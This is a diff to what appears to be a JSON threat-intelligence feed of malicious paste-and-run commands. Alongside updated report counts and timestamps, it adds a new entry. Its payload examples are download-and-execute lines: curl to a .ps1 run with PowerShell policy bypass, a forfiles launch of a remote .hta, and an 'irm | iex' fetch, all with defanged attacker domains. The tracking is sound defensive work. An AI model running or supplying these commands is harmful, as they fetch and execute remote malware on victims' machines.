@@ -413,9 +413,9 @@
   {
     "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
     "DistinctPayloadCount": 1,
-    "ReportCount": 23,
+    "ReportCount": 24,
     "FirstSeen": "2026-12-15T02:46:17.500000+00:00",
-    "LastSeen": "2026-12-17T23:05:44.108000+00:00",
+    "LastSeen": "2026-12-17T23:31:49.338000+00:00",
     "ReportIds": [
       "cmxo3o2td15fk0omll6wvwvf2",
       "cmxqzjsnk02zz0omlsr1z9hw6",
@@ -439,7 +439,8 @@
       "cmxrdsg4604rz0omls4a632fa",
       "cmxrdskp904sj0oml7dsyz4ge",
       "cmxrdsn3p04t10omlok1q9svh",
-      "cmxs63zvj05gx0omlniuzbegh"
+      "cmxs63zvj05gx0omlniuzbegh",
+      "cmxs71jtw05lb0oml4tjwptcq"
     ],
     "PayloadExamples": [
       "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1"
@@ -881,6 +882,19 @@
     ],
     "PayloadExamples": [
       "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\""
+    ]
+  },
+  {
+    "Pattern": "irm '<URL>' | iex;",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-17T23:32:11.936000+00:00",
+    "LastSeen": "2026-12-17T23:32:11.936000+00:00",
+    "ReportIds": [
+      "cmxs7211x05lx0omle1hssyjv"
+    ],
+    "PayloadExamples": [
+      "irm 'https://prediyama[.]icu/ofnTgyTO7dVRQL4i=72d216872c5d15a0' | iex;"
     ]
   },
   {
